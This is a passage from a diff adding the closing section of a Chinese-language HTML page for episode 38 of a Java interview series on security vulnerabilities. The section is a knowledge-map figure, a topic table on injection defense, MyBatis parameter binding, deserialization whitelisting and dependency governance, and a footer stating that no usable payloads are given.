+  <text x="328" y="243" text-anchor="middle" font-size="11" fill="#c62828">26</text>
+  <rect x="358" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="380" y="243" text-anchor="middle" font-size="11" fill="#c62828">27</text>
+  <rect x="410" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="432" y="243" text-anchor="middle" font-size="11" fill="#c62828">28</text>
+  <rect x="462" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="484" y="243" text-anchor="middle" font-size="11" fill="#c62828">32</text>
+  <rect x="514" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="536" y="243" text-anchor="middle" font-size="11" fill="#c62828">33</text>
+  <rect x="566" y="225" width="44" height="26" rx="4" fill="#fff" stroke="#c62828" stroke-width="1.2"/>
+  <text x="588" y="243" text-anchor="middle" font-size="11" fill="#c62828">37</text>
+  <rect x="618" y="225" width="52" height="26" rx="4" fill="#c62828" stroke="#c62828" stroke-width="1.5"/>
+  <text x="644" y="243" text-anchor="middle" font-size="11" font-weight="700" fill="#fff">38 ★</text>
+  <!-- note -->
+  <rect x="36" y="272" width="828" height="32" rx="5" fill="#f7f9fb" stroke="#d4dae1" stroke-width="1"/>
+  <text x="450" y="293" text-anchor="middle" font-size="11" fill="#1a1d21">本期接缝：33 认证 · 24 MyBatis · 28 可观测（打点）· 09 排查（取证）· 18 幂等（防重）</text>
+</svg>
+<figcaption><b>图 13</b> · 全 38 期知识地图。安全不是一个独立板块，它渗透在每个板块的接缝里——<b>05 讲数据库怎么想、24 讲框架怎么问、38 讲哪些口子会被打穿</b>。</figcaption>
+</figure>
+
+<table>
+<thead><tr><th>板块</th><th>期号</th><th>一句话抓手</th></tr></thead>
+<tbody>
+<tr><td>注入防御</td><td>38</td><td>数据不进语法层（实测 3/0/4 行）</td></tr>
+<tr><td>ORM 边界</td><td>38 + 24</td><td><code>#{}</code> vs <code>${}</code>，24 期讲 MyBatis 执行链</td></tr>
+<tr><td>反序列化</td><td>38</td><td>钩子起点 hashCode，终点 exec，白名单是唯一解</td></tr>
+<tr><td>认证授权</td><td>33</td><td>你是谁 / 你能动谁，本期 L11 接缝</td></tr>
+<tr><td>依赖治理</td><td>38</td><td>传递依赖爆炸半径，SCA 三步</td></tr>
+<tr><td>可观测接缝</td><td>28</td><td>过滤器命中打点、审计日志属于可观测</td></tr>
+<tr><td>排查接缝</td><td>09</td><td>被打穿后的取证与止血</td></tr>
+</tbody>
+</table>
+
+<div class="foot">
+  <p>Java 面试深挖 · 第 38 期 · 安全漏洞攻防（注入 / 反序列化 / 依赖治理）。两条实测线：SQL 注入（sqlite3，3/0/4 行）与 Java 反序列化（JDK 21，75 字节流解剖 + JEP 290 白名单拦截）。所有利用链只讲结构不给可用载荷。</p>
+</div>
+
+<div class="next">
+  <strong>下期建议主题</strong>：第 39 期 Java 性能优化方法论（压测模型 → 瓶颈定位 → 优化四板斧：算法 / 并发 / IO / 缓存 → 优化的度量与回退），与 12 期（JVM 调优）、30 期（容量）衔接成完整性能线。
+</div>
+
+</div>
+</body>
+</html>
